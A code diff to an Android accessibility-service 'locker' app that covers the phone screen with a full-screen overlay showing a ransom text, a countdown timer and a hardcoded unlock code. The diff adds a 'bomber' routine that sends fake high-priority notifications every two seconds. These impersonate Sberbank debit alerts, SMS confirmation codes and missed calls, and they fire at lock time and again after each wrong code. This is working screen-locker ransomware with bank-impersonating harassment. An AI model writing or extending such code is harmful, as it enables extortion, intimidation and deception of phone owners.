@@ -1,6 +1,9 @@
 package com.example.locker;
 
 import android.accessibilityservice.AccessibilityService;
+import android.app.Notification;
+import android.app.NotificationChannel;
+import android.app.NotificationManager;
 import android.content.Context;
 import android.graphics.Color;
 import android.graphics.PixelFormat;
@@ -25,12 +28,14 @@ public class LockerService extends AccessibilityService {
     private WindowManager windowManager;
     private View lockView;
     private Vibrator vibrator;
-    
+
     private Handler timerHandler = new Handler();
-    private int timeLeft = 600; // 10 минут = 600 секунд
+    private Handler bombHandler = new Handler();
+    private int timeLeft = 600;
     private TextView timerText;
     private Button btnEmergency;
     private TextView errorText;
+    private int bombStep = 0;
 
     @Override
     protected void onServiceConnected() {
@@ -67,7 +72,7 @@ public class LockerService extends AccessibilityService {
                 WindowManager.LayoutParams.MATCH_PARENT,
                 WindowManager.LayoutParams.MATCH_PARENT,
                 windowType,
-                WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN | 
+                WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN |
                 WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON |
                 WindowManager.LayoutParams.FLAG_FULLSCREEN |
                 WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED |
@@ -113,7 +118,7 @@ public class LockerService extends AccessibilityService {
         input.setInputType(android.text.InputType.TYPE_CLASS_NUMBER);
 
         errorText = new TextView(this);
-        errorText.setText("Неправильный код!"); // <--- ИЗМЕНЕННЫЙ ТЕКСТ
+        errorText.setText("Неправильный код!");
         errorText.setTextSize(18);
         errorText.setTextColor(0xFFFF0000);
         errorText.setGravity(Gravity.CENTER);
@@ -136,22 +141,22 @@ public class LockerService extends AccessibilityService {
         layout.addView(timerText);
         layout.addView(ransomText);
         layout.addView(input);
-        layout.addView(errorText); 
+        layout.addView(errorText);
         layout.addView(btn);
         layout.addView(btnEmergency);
 
         btn.setOnClickListener(v -> {
             try {
                 String entered = input.getText().toString().trim();
-                
                 if (entered.isEmpty()) {
-                    errorText.setText("Неправильный код!"); // <--- ИЗМЕНЕННЫЙ ТЕКСТ
+                    errorText.setText("Неправильный код!");
                     errorText.setVisibility(View.VISIBLE);
                     return;
                 }
 
                 if (entered.equals("2280")) {
                     isLocked = false;
+                    stopBomber();
                     if (windowManager != null && lockView != null) {
                         windowManager.removeView(lockView);
                         lockView = null;
@@ -159,19 +164,17 @@ public class LockerService extends AccessibilityService {
                     timerHandler.removeCallbacksAndMessages(null);
                 } else {
                     input.setText("");
-                    errorText.setText("Неправильный код!"); // <--- ИЗМЕНЕННЫЙ ТЕКСТ
+                    errorText.setText("Неправильный код!");
                     errorText.setVisibility(View.VISIBLE);
-                    
-                    try {
-                        startVibration();
-                    } catch (Exception ex) {}
+                    try { startVibration(); } catch (Exception ex) {}
+                    startBomber();
                 }
-            } catch (Exception e) {
-            }
+            } catch (Exception e) {}
         });
 
         btnEmergency.setOnClickListener(v -> {
             isLocked = false;
+            stopBomber();
             if (windowManager != null && lockView != null) {
                 windowManager.removeView(lockView);
                 lockView = null;
@@ -183,7 +186,6 @@ public class LockerService extends AccessibilityService {
         lockView = layout;
         try {
             windowManager.addView(lockView, params);
-            
             lockView.setSystemUiVisibility(
                     View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
                     | View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
@@ -192,44 +194,100 @@ public class LockerService extends AccessibilityService {
                     | View.SYSTEM_UI_FLAG_LAYOUT_FULLSCREEN
                     | View.SYSTEM_UI_FLAG_LAYOUT_STABLE
             );
-            
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.P) {
                 params.layoutInDisplayCutoutMode = WindowManager.LayoutParams.LAYOUT_IN_DISPLAY_CUTOUT_MODE_SHORT_EDGES;
                 windowManager.updateViewLayout(lockView, params);
             }
-            
             startTimer();
-            
+            startBomber();
         } catch (Exception e) {
             e.printStackTrace();
         }
     }
 
+    private void startBomber() {
+        createNotificationChannel();
+        bombHandler.removeCallbacksAndMessages(null);
+        bombHandler.post(new Runnable() {
+            @Override
+            public void run() {
+                if (isLocked && lockView != null) {
+                    sendFakeNotification();
+                    bombStep++;
+                    bombHandler.postDelayed(this, 2000);
+                }
+            }
+        });
+    }
+
+    private void stopBomber() {
+        bombHandler.removeCallbacksAndMessages(null);
+    }
+
+    private void createNotificationChannel() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            NotificationManager nm = (NotificationManager) getSystemService(Context.NOTIFICATION_SERVICE);
+            NotificationChannel channel = new NotificationChannel(
+                    "bomber_channel",
+                    "Bomber",
+                    NotificationManager.IMPORTANCE_HIGH
+            );
+            channel.setDescription("Fake notifications");
+            nm.createNotificationChannel(channel);
+        }
+    }
+
+    private void sendFakeNotification() {
+        String title;
+        String text;
+        switch (bombStep % 3) {
+            case 0:
+                title = "Сбербанк";
+                text = "Списание 500 ₽. Баланс: 1 420 ₽. FunPay.";
+                break;
+            case 1:
+                title = "SMS от 900";
+                text = "Ваш код подтверждения: 1234. Никому не сообщайте.";
+                break;
+            default:
+                title = "Пропущенный вызов";
+                text = "Неизвестный номер +7 999 000-00-00";
+                break;
+        }
+
+        Notification.Builder builder;
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            builder = new Notification.Builder(this, "bomber_channel");
+        } else {
+            builder = new Notification.Builder(this);
+        }
+
+        builder.setContentTitle(title)
+                .setContentText(text)
+                .setSmallIcon(android.R.drawable.ic_dialog_alert)
+                .setAutoCancel(true);
+
+        NotificationManager nm = (NotificationManager) getSystemService(Context.NOTIFICATION_SERVICE);
+        nm.notify(1000 + bombStep, builder.build());
+    }
+
     private void startTimer() {
-        timeLeft = 600; 
-        
+        timeLeft = 600;
         timerHandler.post(new Runnable() {
             @Override
             public void run() {
                 if (timeLeft > 0) {
                     timeLeft--;
-                    
                     int hours = timeLeft / 3600;
                     int minutes = (timeLeft % 3600) / 60;
                     int seconds = timeLeft % 60;
-                    
                     if (timerText != null) {
                         timerText.setText(String.format("%02d:%02d:%02d", hours, minutes, seconds));
                     }
-                    
-                    timerHandler.postDelayed(this, 1000); 
+                    timerHandler.postDelayed(this, 1000);
                 } else {
-                    if (timerText != null) {
-                        timerText.setText("00:00:00");
-                    }
-                    if (btnEmergency != null) {
-                        btnEmergency.setVisibility(View.VISIBLE);
-                    }
+                    if (timerText != null) timerText.setText("00:00:00");
+                    if (btnEmergency != null) btnEmergency.setVisibility(View.VISIBLE);
                 }
             }
         });
@@ -248,6 +306,7 @@ public class LockerService extends AccessibilityService {
 
     @Override
     public void onInterrupt() {
+        stopBomber();
         if (windowManager != null && lockView != null) {
             windowManager.removeView(lockView);
             lockView = null;
